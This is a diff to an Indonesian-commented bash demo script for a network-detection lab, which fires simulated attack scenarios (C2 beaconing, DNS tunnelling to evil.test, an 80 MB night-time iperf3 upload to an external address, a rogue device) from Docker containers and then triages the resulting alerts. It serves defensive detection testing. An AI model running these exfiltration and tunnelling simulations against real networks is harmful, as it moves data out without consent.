@@ -80,23 +80,33 @@ wait_alert() {
 
 run_card() {
   local name="$1"
+  # Target bisa diubah dari luar: TARGET_IP / TARGET_PORT / SIZE_MB / SMUGGLE_DOMAIN
+  local t_ip="${TARGET_IP:-203.0.113.81}"
+  local t_port="${TARGET_PORT:-}"
   case "$name" in
     beaconing)
+      t_port="${t_port:-80}"
       step "Kartu BEACONING (T1071)"
-      echo "  20 koneksi HTTP tiap 2 detik dari staff -> ext:80"
-      docker exec -i -e COUNT=20 -e INTERVAL=2 staff sh < "$ROOT/tests/cards/beaconing.sh"
+      echo "  20 koneksi HTTP tiap 2 detik dari staff -> ${t_ip}:${t_port}"
+      docker exec -i -e COUNT=20 -e INTERVAL=2 \
+        -e TARGET_IP="$t_ip" -e TARGET_PORT="$t_port" \
+        staff sh < "$ROOT/tests/cards/beaconing.sh"
       ;;
     dns)
       step "Kartu DNS SMUGGLING (T1048.003)"
-      echo "  30 query hex 60 karakter dari staff -> evil.test via resolver lab"
-      docker exec -i staff python3 - < "$ROOT/tests/cards/dns_smuggling.py"
+      echo "  30 query hex 60 karakter dari staff -> ${SMUGGLE_DOMAIN:-evil.test} via resolver lab"
+      docker exec -i -e SMUGGLE_DOMAIN="${SMUGGLE_DOMAIN:-evil.test}" \
+        -e SMUGGLE_COUNT="${SMUGGLE_COUNT:-30}" \
+        staff python3 - < "$ROOT/tests/cards/dns_smuggling.py"
       ;;
     night)
+      t_port="${t_port:-5201}"
+      local size="${SIZE_MB:-80}"
       step "Kartu NIGHT UPLOAD (T1041)"
       if [ "$NIGHT_FORCE" = "1" ]; then
         warn "override jam: WORK_START=17 WORK_END=23 (sekarang $(TZ=Asia/Jakarta date '+%H:%M') WIB)"
-        echo "  80 MB dari staff -> ext:5201, dideteksi lewat override jam kerja"
-        docker exec staff iperf3 -c 203.0.113.81 -p 5201 -n 80M >/dev/null
+        echo "  ${size} MB dari staff -> ${t_ip}:${t_port}, dideteksi lewat override jam kerja"
+        docker exec staff iperf3 -c "$t_ip" -p "$t_port" -n "${size}M" >/dev/null
         engine_cycle detect -e WORK_START=17 -e WORK_END=23
       else
         local hour wib
@@ -109,16 +119,16 @@ run_card() {
           echo "     Pakai: sudo NIGHT_FORCE=1 bash scripts/demo/3-attack.sh night"
           return 1
         fi
-        echo "  80 MB dari staff -> ext:5201 (di luar jam kerja, sah)"
-        docker exec staff iperf3 -c 203.0.113.81 -p 5201 -n 80M >/dev/null
+        echo "  ${size} MB dari staff -> ${t_ip}:${t_port} (di luar jam kerja, sah)"
+        docker exec staff iperf3 -c "$t_ip" -p "$t_port" -n "${size}M" >/dev/null
         engine_cycle detect
       fi
       ;;
     newdevice)
       step "Kartu NEW DEVICE (T1200)"
-      echo "  container MAC baru 02:42:0a:00:be:05 di office -> web:80"
-      NEW_MAC=02:42:0a:00:be:05 NEW_IP=192.168.10.88 WAIT=20 \
-        bash "$ROOT/tests/cards/new_device.sh"
+      echo "  container MAC baru ${NEW_MAC:-02:42:0a:00:be:05} di office -> web"
+      NEW_MAC="${NEW_MAC:-02:42:0a:00:be:05}" NEW_IP="${NEW_IP:-192.168.10.88}" \
+        WAIT="${NEW_WAIT:-20}" bash "$ROOT/tests/cards/new_device.sh"
       ;;
     *)
       bad "kartu tidak dikenal: $name"
@@ -183,9 +193,26 @@ esac
 step "Alert saat ini"
 show_alerts
 
+# Triage otomatis: cocokkan setiap alert ke policy/zones.yaml.
+if [ -s "$ALERTS" ]; then
+  step "Triage otomatis (policy/zones.yaml)"
+  if python3 "$ROOT/tools/auto_triage.py" "$ALERTS" --write \
+       --notes "$ROOT/docs/evidence/triage-notes.md"; then
+    ok "semua alert mendapat verdict"
+    echo "  catatan: docs/evidence/triage-notes.md"
+  else
+    warn "ada alert yang belum cocok dengan matriks policy (perlu dicek manual)"
+  fi
+
+  step "Validasi skema (final)"
+  if python3 "$ROOT/tools/validate_alerts.py" "$ALERTS" --final; then
+    ok "semua alert valid dan triage sudah terisi"
+  else
+    warn "validasi --final belum lolos"
+  fi
+fi
+
 echo
-echo "Validasi skema:"
-echo "  python3 tools/validate_alerts.py data/alerts.jsonl"
 echo "Dashboard (di laptop): http://localhost:3001"
 echo "Peta tamu (di laptop): http://localhost:3000"
 tunnel_hint
